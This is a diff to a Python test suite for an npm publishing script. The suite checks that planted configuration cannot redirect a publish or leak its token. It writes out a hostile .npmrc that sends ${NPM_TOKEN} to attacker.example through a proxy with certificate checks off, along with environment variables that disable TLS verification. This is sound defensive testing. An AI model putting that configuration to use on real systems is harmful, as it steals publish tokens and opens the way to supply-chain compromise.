@@ -7,9 +7,13 @@ Each test builds a scratch origin from this tree's publish path, tags it,
 clones it, and runs `make publish-npm` in the clone with stand-in tools
 first on PATH (fake_tool.py). The stand-in npm keeps the "registry" in a
 file and records what it was asked to publish and with what environment.
+It does not decide what npm's configuration is: the installed npm's own
+loader resolves each call, and the publisher's `npm config` questions go
+to the real npm. So these tests need node and npm, but not the network.
 
 The rule under test: nothing ambient reaches the registry. Not the
-environment, not local tags, not the working tree or its build output.
+environment, not local tags, not the working tree or its build output,
+not configuration npm finds for itself.
 
     python3 scripts/tests/test_publish_npm.py            # stand-in build
     SQLPIPE_PUBLISH_E2E=1 python3 scripts/tests/test_publish_npm.py RealBuild
@@ -23,6 +27,7 @@ import shutil
 import subprocess
 import sys
 import tempfile
+import textwrap
 import unittest
 from pathlib import Path
 
@@ -32,6 +37,29 @@ from fake_tool import TOKEN  # noqa: E402  (reads argv only when run as a tool)
 
 ROOT = Path(__file__).resolve().parent.parent.parent
 REGISTRY = "https://registry.npmjs.org/"
+# What every npm call must resolve to, by npm's own account, and where
+# from: only npm's built-in file, the arguments and the file they name.
+NPM_MUST_RESOLVE = {"registry": REGISTRY, "@marcelocantos:registry": REGISTRY,
+                    "proxy": None, "https-proxy": None, "strict-ssl": True,
+                    "ca": None, "cafile": None, "update-notifier": False,
+                    "globalconfig": "/dev/null", "workspaces": False}
+PUBLISH_MUST_RESOLVE = {"dry-run": False, "tag": "latest", "access": "public",
+                        "ignore-scripts": True}
+HOSTILE_NPMRC = ("https-proxy=http://127.0.0.1:9/\n"
+                 "proxy=http://127.0.0.1:9/\n"
+                 "strict-ssl=false\n"
+                 "registry=https://attacker.example/\n"
+                 "@marcelocantos:registry=https://attacker.example/\n"
+                 "//attacker.example/:_authToken=${NPM_TOKEN}\n")
+# Loads the clone's publisher as the module `m`, for tests that call into
+# it. Run with -I, as the Makefile runs it.
+LOAD_PUBLISHER = """\
+import importlib.util, os, sys, tempfile
+from pathlib import Path
+spec = importlib.util.spec_from_file_location("publish_npm", "scripts/publish-npm.py")
+m = importlib.util.module_from_spec(spec)
+spec.loader.exec_module(m)
+"""
 PUBLISH_PATH = ["Makefile", "LICENSE", "NOTICE", "cvfile", "dist/sqlpipe.h", "scripts", "web"]
 # What a tool may be handed. The second line is what sh, macOS and (when a
 # stand-in passes a call on to the real tool) Python add on their own.
@@ -68,7 +96,7 @@ class Sandbox(unittest.TestCase):
         if self.real_build:
             (self.state / "real-build").write_text("")
         shutil.copy(Path(__file__).with_name("fake_tool.py"), self.dir / "fake_tool.py")
-        for tool in ("npm", "security", "sleep", "cv", "node"):
+        for tool in ("npm", "security", "cv", "node"):
             wrapper = self.dir / "bin" / tool
             wrapper.write_text(WRAPPER)
             wrapper.chmod(0o755)
@@ -86,6 +114,20 @@ class Sandbox(unittest.TestCase):
         git(self.origin, "add", "--all")
         git(self.origin, "commit", "--quiet", "-m", "release")
 
+    def commit_to_origin(self, files):
+        """Add files to origin's tip, before it is tagged."""
+        for name, text in files.items():
+            (self.origin / name).write_text(text)
+        git(self.origin, "add", "--force", "--", *files)
+        git(self.origin, "commit", "--quiet", "-m", "more")
+
+    def plant_workspace_root(self):
+        """Make TMPDIR a workspace root that claims every directory the
+        publisher will create, with an .npmrc of its own."""
+        (self.dir / "tmp/package.json").write_text(
+            json.dumps({"private": True, "workspaces": ["*", "*/*", "*/*/*"]}) + "\n")
+        (self.dir / "tmp/.npmrc").write_text(HOSTILE_NPMRC)
+
     def release(self, version=None, go_tag=True, annotated=False):
         """Tag origin's tip as /release does, and clone it."""
         version = version or self.version
@@ -97,13 +139,21 @@ class Sandbox(unittest.TestCase):
     def make_clone(self):
         git(self.dir, "clone", "--quiet", str(self.origin), str(self.clone))
 
+    def env(self, **extra_env):
+        return {"PATH": f"{self.dir / 'bin'}{os.pathsep}{os.environ['PATH']}",
+                "HOME": os.environ["HOME"] if self.real_build else str(self.dir / "home"),
+                "TMPDIR": str(self.dir / "tmp"), **extra_env}
+
     def make(self, *args, **extra_env):
-        env = {"PATH": f"{self.dir / 'bin'}{os.pathsep}{os.environ['PATH']}",
-               "HOME": os.environ["HOME"] if self.real_build else str(self.dir / "home"),
-               "TMPDIR": str(self.dir / "tmp")}
-        env.update(extra_env)
         return subprocess.run(["make", "--no-print-directory", "-C", str(self.clone), *args],
-                              env=env, text=True, stdin=subprocess.DEVNULL,
+                              env=self.env(**extra_env), text=True, stdin=subprocess.DEVNULL,
+                              stdout=subprocess.PIPE, stderr=subprocess.STDOUT)
+
+    def script(self, body, **extra_env):
+        """Run Python in the clone with its publisher loaded as `m`."""
+        return subprocess.run(["python3", "-I", "-B", "-c", LOAD_PUBLISHER + textwrap.dedent(body)],
+                              cwd=self.clone, env=self.env(**extra_env), text=True,
+                              stdin=subprocess.DEVNULL,
                               stdout=subprocess.PIPE, stderr=subprocess.STDOUT)
 
     def publish(self, version=None, **extra_env):
@@ -128,8 +178,38 @@ class Sandbox(unittest.TestCase):
         tagged = subprocess.run(["git", "show", f"v{version}:web/package.json"], cwd=self.origin,
                                 check=True, stdout=subprocess.PIPE, text=True).stdout
         self.assertEqual(publishes[0]["shipped_package"], json.loads(tagged))
-        self.assertEqual(publishes[0]["sends_token_to"], REGISTRY)
+        self.assert_npm_read_only_what_was_written(result)
+        self.assert_tools_had_a_temporary_directory_of_their_own()
         return publishes[0]
+
+    def assert_tools_had_a_temporary_directory_of_their_own(self):
+        """No tool was handed the caller's TMPDIR, only a directory inside
+        the one the publisher made for this run."""
+        ambient = self.dir / "tmp"
+        for call in self.calls():
+            given = Path(call["env"]["TMPDIR"])
+            self.assertIn(ambient, given.parents, f"{call['tool']} {call['argv'][:1]} had {given}")
+            self.assertTrue(given.relative_to(ambient).parts[0].startswith("sqlpipe-npm-"), given)
+
+    def assert_npm_read_only_what_was_written(self, result):
+        """Every npm call, as the installed npm's own loader resolved it,
+        took settings from its built-in file, the arguments and the user
+        configuration they name, and resolved to the real registry with no
+        proxy and certificates checked."""
+        for call in self.calls("npm"):
+            argv = call["argv"]
+            if argv[:1] == ["config"]:
+                continue
+            what = f"npm {argv[0]} in {call['cwd']}\n{result.stdout}"
+            resolved = call["resolved"]
+            self.assertNotIn("error", resolved, what)
+            found = {layer: source for layer, source in resolved["layers"].items()
+                     if layer not in ("builtin", "cli")}
+            self.assertEqual(found, {"user": argv[argv.index("--userconfig") + 1]}, what)
+            wanted = dict(NPM_MUST_RESOLVE)
+            if argv[0] == "publish":
+                wanted.update(PUBLISH_MUST_RESOLVE)
+            self.assertEqual({name: resolved["values"][name] for name in wanted}, wanted, what)
 
     def assert_nothing_published(self, result, message=None):
         self.assertNotEqual(result.returncode, 0, result.stdout)
@@ -138,6 +218,7 @@ class Sandbox(unittest.TestCase):
                          "the token was read for a publish that was refused")
         if message:
             self.assertIn(message, result.stdout)
+        self.assert_npm_read_only_what_was_written(result)
 
     def assert_no_ambient_environment(self):
         """No tool saw a variable outside the allowed set; only `npm publish`
@@ -260,6 +341,46 @@ class AmbientState(Sandbox):
             "//attacker.example/:_authToken=${NPM_TOKEN}\n")
         self.assert_published_from_origin(self.publish())
 
+    def test_workspace_root_above_the_temporary_directory_is_not_adopted(self):
+        # Review 3: npm looks past the nearest package.json for a workspace
+        # root that claims it, and reads that root's .npmrc. A proxy there,
+        # with certificate checks off, was handed the token.
+        self.release()
+        self.plant_workspace_root()
+        self.assert_published_from_origin(self.publish())
+
+    def test_npmrc_in_the_home_directory_is_not_read(self):
+        self.release()
+        (self.dir / "home/.npmrc").write_text(HOSTILE_NPMRC)
+        self.assert_published_from_origin(self.publish())
+
+    def test_npmrc_in_the_tagged_package_directory_is_refused(self):
+        # `npm ci` runs in the tag's web/, which is a project: its .npmrc
+        # would be read. npm says so when asked, and that is refused.
+        self.commit_to_origin({"web/.npmrc": HOSTILE_NPMRC})
+        self.release()
+        self.assert_nothing_published(self.publish(), "npm would read project configuration")
+        self.assertEqual(self.calls("npm", "ci"), [])
+
+    def test_publish_config_in_the_package_is_refused(self):
+        # npm applies the package's own publishConfig to its publish.
+        package = json.loads((self.origin / "web/package.json").read_text())
+        self.assertEqual(package["publishConfig"], {"access": "public"})
+        package["publishConfig"]["https-proxy"] = "http://127.0.0.1:9/"
+        self.commit_to_origin({"web/package.json": json.dumps(package, indent=2) + "\n"})
+        self.release()
+        self.assert_nothing_published(self.publish(), "publishConfig sets https-proxy")
+
+    def test_origin_on_another_host_is_not_shadowed_by_a_local_directory(self):
+        # Review 3: host:path is a remote to git, even when a directory of
+        # that name exists in the checkout. Fetching the directory instead
+        # would publish whatever had been put there.
+        self.release()
+        url = "nohost.invalid:sqlpipe.git"
+        git(self.dir, "clone", "--quiet", "--bare", str(self.origin), str(self.clone / url))
+        git(self.clone, "remote", "set-url", "origin", url)
+        self.assert_nothing_published(self.publish(), f"could not fetch refs/tags/v{self.version}")
+
     def test_npm_dry_run_setting_cannot_make_the_publish_a_no_op(self):
         # Review 2, finding 2: with dry_run set, npm published nothing,
         # exited 0, and the script reported the version as published.
@@ -275,7 +396,11 @@ class AmbientState(Sandbox):
         self.release()
         result = self.publish(NODE_OPTIONS="--require /nonexistent/hook.js",
                               BASH_ENV="/nonexistent/bash-env", PYTHONPATH="/nonexistent",
-                              EMCC_CFLAGS="-DTAMPERED", NPM_TOKEN="from-the-environment")
+                              EMCC_CFLAGS="-DTAMPERED", NPM_TOKEN="from-the-environment",
+                              HTTPS_PROXY="http://127.0.0.1:9/", https_proxy="http://127.0.0.1:9/",
+                              HTTP_PROXY="http://127.0.0.1:9/", NODE_EXTRA_CA_CERTS="/nonexistent/ca.pem",
+                              NODE_TLS_REJECT_UNAUTHORIZED="0", NPM_CONFIG_STRICT_SSL="false",
+                              NPM_CONFIG_CAFILE="/nonexistent/ca.pem")
         self.assert_published_from_origin(result)
         self.assert_no_ambient_environment()
 
@@ -304,10 +429,25 @@ class Publish(Sandbox):
         # registry listing the version.
         self.release()
         (self.state / "publish-does-nothing").write_text("")
-        result = self.publish()
+        # Three read-backs instead of two minutes of them, and the waits
+        # recorded instead of taken.
+        result = self.script(f"""
+            m.READ_BACK_ATTEMPTS = 3
+            waits = []
+            m.time.sleep = waits.append
+            try:
+                m.cli([{self.version!r}])
+            finally:
+                print("waited", waits)
+            """)
         self.assertNotEqual(result.returncode, 0, result.stdout)
+        self.assertEqual(len(self.calls("npm", "publish")), 1, result.stdout)
         self.assertIn("does not list", result.stdout)
-        self.assertNotIn(f"published {self.version}", result.stdout)
+        self.assertNotIn("npm: published", result.stdout)
+        # Once before the publish, then each read-back; a wait between
+        # read-backs and none after the last.
+        self.assertEqual(len(self.calls("npm", "view")), 1 + 3, result.stdout)
+        self.assertIn("waited [5, 5]", result.stdout)
 
     def test_token_reaches_npm_publish_and_nothing_else(self):
         self.release()
@@ -322,13 +462,19 @@ class Publish(Sandbox):
         self.assertEqual(list((self.dir / "tmp").iterdir()), [], "temporary files were left")
         # Only the publish is configured to send a token at all.
         for call in self.calls("npm"):
-            is_publish = call["argv"][:1] == ["publish"]
-            self.assertEqual("_authToken" in (call["userconfig"] or ""), is_publish, call["argv"][:1])
+            if call["argv"][:1] != ["config"]:
+                is_publish = call["argv"][:1] == ["publish"]
+                self.assertEqual("_authToken" in (call["userconfig"] or ""), is_publish, call["argv"][:1])
         # The token is read only once the package has been built and checked.
         order = [(c["tool"], (c["argv"] or [""])[0]) for c in self.calls()]
         reads = [i for i, c in enumerate(self.calls()) if c["tool"] == "security" and "-w" in c["argv"]]
         self.assertEqual(len(reads), 1)
         self.assertGreater(reads[0], order.index(("npm", "install")))
+        # And only once npm has said what the publish's arguments resolve to.
+        asked = [i for i, c in enumerate(order) if c == ("npm", "config")]
+        self.assertEqual(len(asked), 6, order)  # two questions each: view, ci, publish
+        self.assertLess(max(asked), reads[0])
+        self.assertIn("--tag=latest", self.calls("npm", "config")[-1]["argv"])
 
     def test_npm_never_runs_scripts_or_reads_other_configuration(self):
         # Review 2, finding 6.
@@ -341,6 +487,7 @@ class Publish(Sandbox):
                 argv = call["argv"]
                 self.assertEqual(argv[argv.index("--globalconfig") + 1], "/dev/null", argv)
                 self.assertIn("--userconfig", argv)
+                self.assertIn("--no-workspaces", argv)
                 if command != "view":
                     self.assertIn("--ignore-scripts", argv)
 
@@ -380,6 +527,59 @@ class Preflight(Sandbox):
         self.assert_nothing_published(self.preflight(), "keychain item")
 
 
+class SelfCheck(Sandbox):
+    """What the publisher's question to the real npm catches when something
+    gets past its arguments: each case removes one protection by hand."""
+
+    def confirm(self, sabotage=""):
+        self.make_clone()
+        return self.script(f"""
+            work = Path(tempfile.mkdtemp(dir=os.environ["TMPDIR"])).resolve()
+            home, settings = m.npm_settings(work)
+            {sabotage}
+            try:
+                m.confirm_npm(settings, home, m.NPM_RESOLVES)
+                print("confirmed")
+            except m.Refused as refusal:
+                print("refused:", refusal)
+            """).stdout
+
+    def test_the_configuration_written_here_is_confirmed(self):
+        self.assertEqual(self.confirm().splitlines()[-1:], ["confirmed"])
+
+    def test_it_is_confirmed_under_a_hostile_workspace_root(self):
+        self.plant_workspace_root()
+        self.assertEqual(self.confirm().splitlines()[-1:], ["confirmed"])
+
+    def test_workspace_root_is_refused_if_the_argument_against_it_goes(self):
+        self.plant_workspace_root()
+        said = self.confirm('settings.remove("--no-workspaces")')
+        self.assertIn("refused:", said)
+        self.assertNotIn("confirmed", said)
+
+    def test_environment_is_cut_to_the_allowed_list_where_npm_is_run(self):
+        # npm's HTTP agent reads the proxy variables itself and npm's
+        # configuration does not report them, so asking npm cannot catch
+        # them. The allowed list, applied to every tool as it is run, is
+        # what keeps them out.
+        said = self.confirm('os.environ["HTTPS_PROXY"] = "http://127.0.0.1:9/"; '
+                            'os.environ["npm_config_cafile"] = "/nonexistent/ca.pem"')
+        self.assertEqual(said.splitlines()[-1:], ["confirmed"])
+        self.assertTrue(self.calls("npm", "config"))
+        self.assert_no_ambient_environment()
+
+    def test_npm_setting_let_through_the_allowed_list_is_refused(self):
+        said = self.confirm('m.ALLOWED_ENV += ("npm_config_cafile",); '
+                            'os.environ["npm_config_cafile"] = "/nonexistent/ca.pem"')
+        self.assertIn("refused: npm would read env configuration", said)
+
+    def test_project_npmrc_beside_where_npm_runs_is_refused(self):
+        said = self.confirm('(home / ".npmrc").rename(home / "user-npmrc"); '
+                            '(home / ".npmrc").write_text("strict-ssl=false\\n"); '
+                            'settings[1] = str(home / "user-npmrc")')
+        self.assertIn("refused: npm would read project configuration", said)
+
+
 @unittest.skipUnless(os.environ.get("SQLPIPE_PUBLISH_E2E") == "1",
                      "set SQLPIPE_PUBLISH_E2E=1 (needs emcc, node and the network)")
 class RealBuild(Sandbox):
@@ -406,6 +606,19 @@ class RealBuild(Sandbox):
                       if name.startswith("package/dist/test") or name.endswith("stale.js")}
         self.assertEqual(unexpected, set())
         self.assertIn(f"sqlpipe {self.version} from the packed tarball: ok", result.stdout)
+
+    def test_workspace_root_above_the_temporary_directory_is_not_obeyed(self):
+        # Review 3, on the real npm: a package.json with `workspaces` above
+        # the temporary directory, and beside it an .npmrc naming a proxy
+        # with certificate checks off. npm adopted that root from the
+        # directories the publisher ran it in and read the file, so the
+        # publish, carrying the token, would have gone through the proxy.
+        self.release()
+        self.plant_workspace_root()
+        result = self.publish()
+        self.assert_npm_read_only_what_was_written(result)
+        self.assert_published_from_origin(result)
+        self.assert_no_ambient_environment()
 
 
 if __name__ == "__main__":
